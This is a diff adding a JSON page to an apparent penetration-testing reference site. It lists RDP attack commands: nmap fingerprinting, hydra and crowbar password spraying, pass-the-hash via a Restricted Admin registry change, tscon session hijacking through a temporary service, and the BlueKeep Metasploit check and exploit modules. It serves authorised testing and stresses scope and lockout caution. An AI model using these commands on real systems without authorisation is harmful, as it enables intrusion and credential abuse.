@@ -1,0 +1,445 @@
+{
+ "slug": "rdp",
+ "title": "RDP — Complete Command Reference",
+ "navTitle": "",
+ "icon": "🖥️",
+ "sector": "network",
+ "group": "network",
+ "groupLabel": "Network Services",
+ "kind": "service",
+ "order": 90,
+ "reviewed": "2026-12-05",
+ "tags": [
+  "rdp"
+ ],
+ "description": "RDP is a desktop, not a shell. Treat it as a credential-validation channel first: one successful logon proves the account, reveals its group membership, and gives you a GUI for proof capture. Spray only after reading the lockout policy, and prefer pass-the-hash or a non-graphical fallback when the desktop is slow or filtered.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "rdp-detect-rdp",
+   "title": "Detect RDP",
+   "rawTitle": "Detect RDP",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "rdp-01",
+     "n": "01",
+     "title": "Confirm the listener and its security layer",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nmap -Pn -p3389 <TARGET_IP>\nnmap -p3389 --script rdp-enum-encryption <TARGET_IP>\nnmap -p3389 --script rdp-ntlm-info <TARGET_IP>\nnmap -p3389 --script rdp-enum-encryption,rdp-ntlm-info <TARGET_IP>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`3389/tcp open`, the security layer (`RDP`, `TLS`, `NLA`), and the NetBIOS/DNS/domain strings from `rdp-ntlm-info`.",
+      "decision": "NLA required → use the domain form in Step 04. NLA optional → older clients may connect with `rdesktop`.",
+      "next": "Step 02.",
+      "mistake": "treating a `credSSP` error as a bad password. It usually means NLA negotiation failed, not that the credential is wrong.",
+      "evidence": "the encryption and NTLM-info output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "rdp",
+     "tags": [
+      "rdp"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "rdp-02",
+     "n": "02",
+     "title": "Read the pre-auth leak",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nmap -p3389 --script rdp-ntlm-info <TARGET_IP>\nnmap -p3389 --script rdp-vuln-ms12-020 <TARGET_IP>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the computer name, DNS domain, forest, and OS build — all before authentication.",
+      "decision": "the domain name is new → feed it to AD enumeration. The build is old → check BlueKeep in Step 07.",
+      "next": "Step 03.",
+      "mistake": "ignoring the pre-auth hostname. It often reveals the naming convention you need for usernames.",
+      "evidence": "the NTLM-info block."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "rdp",
+     "tags": [
+      "rdp"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "rdp-anonymous-access",
+   "title": "Anonymous access",
+   "rawTitle": "Anonymous access",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "rdp-03",
+     "n": "03",
+     "title": "Spray without locking accounts",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "cat <USERLIST>\ncrowbar -b rdp -s <TARGET_IP>/32 -U <USERLIST> -c 'password123'\ncrowbar -b rdp -s <TARGET_IP>/32 -u administrator -C <WORDLIST>\nhydra -L <USERLIST> -p 'password123' <TARGET_IP> rdp -t 1\nhydra -l administrator -P <WORDLIST> <TARGET_IP> rdp -t 1"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "read the domain password policy first (Passwords page). `crowbar` is not installed on the audit host; use the `hydra` equivalent or install it.",
+      "lookFor": "one valid pair and the response time difference between a bad password and a locked account.",
+      "decision": "a hit → Step 04. Lockout threshold is low → stop after one attempt per account.",
+      "next": "Step 04.",
+      "mistake": "running hydra with its default thread count. RDP spraying locks accounts faster than almost any other protocol.",
+      "evidence": "the policy you respected, the attempt count, and the valid pair."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "rdp",
+     "tags": [
+      "rdp"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "rdp-04",
+     "n": "04",
+     "title": "Connect with xfreerdp",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "xfreerdp /v:<TARGET_IP> /u:<USERNAME> /p:'<PASSWORD>' /cert:ignore +clipboard\nxfreerdp /v:<TARGET_IP> /u:<DOMAIN>\\\\<USERNAME> /p:'<PASSWORD>' /cert:ignore /dynamic-resolution /drive:share,/tmp\nxfreerdp /v:<TARGET_IP> /u:<USERNAME> /p:'<PASSWORD>' /sec:nla /cert:ignore\nxfreerdp /v:<TARGET_IP> /u:<USERNAME> /p:'<PASSWORD>' /admin"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a desktop session as the account, and the drive redirection appearing as `\\\\tsclient\\share`.",
+      "decision": "desktop reached → capture proof and enumerate. `credSSP` or NLA error → try `/sec:tls` or update FreeRDP.",
+      "next": "local enumeration from the desktop.",
+      "mistake": "concluding the credential is bad because RDP refused it. Test the same account over SMB or WinRM first.",
+      "evidence": "a screenshot showing the desktop and host identity, plus `whoami` in a terminal."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "rdp",
+     "tags": [
+      "rdp"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "rdp-exploit",
+   "title": "Exploit",
+   "rawTitle": "Exploit",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "rdp-05",
+     "n": "05",
+     "title": "Pass the hash with Restricted Admin",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "either",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "reg add \"HKLM\\System\\CurrentControlSet\\Control\\Lsa\" /t REG_DWORD /v DisableRestrictedAdmin /d 0x0 /f\nxfreerdp /v:<TARGET_IP> /u:<USERNAME> /pth:<NTHASH> /restricted-admin /cert:ignore\nxfreerdp /v:<TARGET_IP> /u:<USERNAME> /pth:<NTHASH> /cert:ignore"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a desktop opened with the NT hash instead of a password.",
+      "decision": "works → the hash is enough for interactive access. `Restricted Admin` disabled → you need the registry change on the target or another protocol.",
+      "next": "proof capture.",
+      "mistake": "pasting a full `LM:NT` pair into `/pth:`. The flag expects the 32-hex NT hash only.",
+      "evidence": "the command with the hash redacted and the resulting session."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "rdp",
+     "tags": [
+      "rdp"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "rdp-06",
+     "n": "06",
+     "title": "Hijack a disconnected session",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "windows",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "query user\nqwinsta\ntscon 2 /dest:rdp-tcp#13\nsc.exe create sessionhijack binpath= \"cmd.exe /c tscon 2 /dest:rdp-tcp#13\"\nnet start sessionhijack\nsc.exe delete sessionhijack"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "SYSTEM on the target and an existing session ID from `query user`.",
+      "lookFor": "a session that changes state to `Active` under your connection.",
+      "decision": "hijack succeeds → you are in the other user's desktop. `Access denied` → you are not SYSTEM.",
+      "next": "proof capture.",
+      "mistake": "leaving the temporary service installed. Delete it immediately after the hijack.",
+      "evidence": "the session table before and after, and the service cleanup."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "rdp",
+     "tags": [
+      "rdp"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "rdp-07",
+     "n": "07",
+     "title": "Check BlueKeep without crashing the host",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "msfconsole -q -x 'use auxiliary/scanner/rdp/cve_2019_0708_bluekeep; set RHOSTS <TARGET_IP>; run; exit'\nmsfconsole -q -x 'use exploit/windows/rdp/cve_2019_0708_bluekeep_rce; set RHOSTS <TARGET_IP>; check; exit'\npython3 bluekeep_check.py <TARGET_IP>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "only run the scanner/check module first. The exploit module can blue-screen an unpatched target; never fire it without an explicit scope decision.",
+      "lookFor": "`The target is vulnerable` from the check module, and a Windows 7 / Server 2008 R2 build.",
+      "decision": "vulnerable and in scope → discuss the risk before running the exploit. Patched → stop.",
+      "next": "only with authorisation, the exploit module.",
+      "mistake": "treating a vulnerable check as permission to exploit. BlueKeep is unstable and can take the host down.",
+      "evidence": "the check output and the OS build."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "rdp",
+     "tags": [
+      "rdp"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "rdp-08",
+     "n": "08",
+     "title": "Fall back to a non-graphical channel",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nmap -p5985,5986 <TARGET_IP>\nevil-winrm -i <TARGET_IP> -u <USERNAME> -p '<PASSWORD>'\nimpacket-wmiexec <DOMAIN>/<USERNAME>:'<PASSWORD>'@<TARGET_IP>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "WinRM or WMI answering when RDP is filtered or too slow.",
+      "decision": "WinRM opens → use the WinRM page. Only WMI works → wmiexec gives command execution without a desktop.",
+      "next": "the WinRM page or local enumeration.",
+      "mistake": "forcing a GUI over a high-latency pivot. A shell is faster and captures proof just as well.",
+      "evidence": "the protocol that worked and the command output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "rdp",
+     "tags": [
+      "rdp"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "rdp-decision-tree",
+   "title": "Decision tree",
+   "rawTitle": "Decision tree",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Finding",
+      "Do this",
+      "Do not"
+     ],
+     "rows": [
+      [
+       "3389 open",
+       "Fingerprint NLA (Step 01)",
+       "Assume a credential is valid"
+      ],
+      [
+       "NLA required",
+       "Domain logon form (Step 04)",
+       "Blame the password on `credSSP`"
+      ],
+      [
+       "Lockout threshold low",
+       "One attempt per account (Step 03)",
+       "Use hydra defaults"
+      ],
+      [
+       "Valid credential",
+       "xfreerdp (Step 04)",
+       "Skip SMB/WinRM validation"
+      ],
+      [
+       "NT hash only",
+       "Restricted Admin (Step 05)",
+       "Paste `LM:NT` into `/pth:`"
+      ],
+      [
+       "Old Windows build",
+       "BlueKeep check (Step 07)",
+       "Run the exploit without scope approval"
+      ],
+      [
+       "RDP unusable",
+       "WinRM or WMI (Step 08)",
+       "Fight a laggy desktop"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "rdp-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "`credSSP` error",
+       "NLA negotiation",
+       "`/cert:ignore`, `/sec:tls`, or update FreeRDP"
+      ],
+      [
+       "`Account restrictions`",
+       "User lacks RDP rights",
+       "Add to Remote Desktop Users or use another account"
+      ],
+      [
+       "Black screen after login",
+       "Session or driver issue",
+       "Reconnect with `/dynamic-resolution`"
+      ],
+      [
+       "`ERRCONNECT_CONNECT_TRANSPORT_FAILED`",
+       "Port filtered or wrong host",
+       "Re-scan 3389"
+      ],
+      [
+       "Hydra locks accounts",
+       "Too many threads",
+       "`-t 1`, one password per account"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "rdp-evidence",
+   "title": "Evidence",
+   "rawTitle": "Evidence",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The NLA posture and pre-auth host/domain leak.",
+      "The account and protocol that worked.",
+      "A desktop screenshot showing host identity and `whoami`.",
+      "For pass-the-hash: the account and the fact that no plaintext was used.",
+      "For BlueKeep: the check result, not just the exploit attempt."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "rdp-references",
+   "title": "References",
+   "rawTitle": "References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "`man xfreerdp`, `man hydra`, `crowbar -h`.",
+      "BlueKeep CVE-2019-0708:"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "rdp-verification-note",
+   "title": "Verification note",
+   "rawTitle": "Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Commands were adapted from the private lotus-vault field notes and checked against the local `xfreerdp` and `rdesktop` help output. `crowbar` is not installed on the audit host. No RDP target was contacted, so every step is **Documented**. Pass-the-hash, session hijacking, and BlueKeep are configuration dependent and marked **Advanced**."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 8,
+ "commandCount": 8
+}
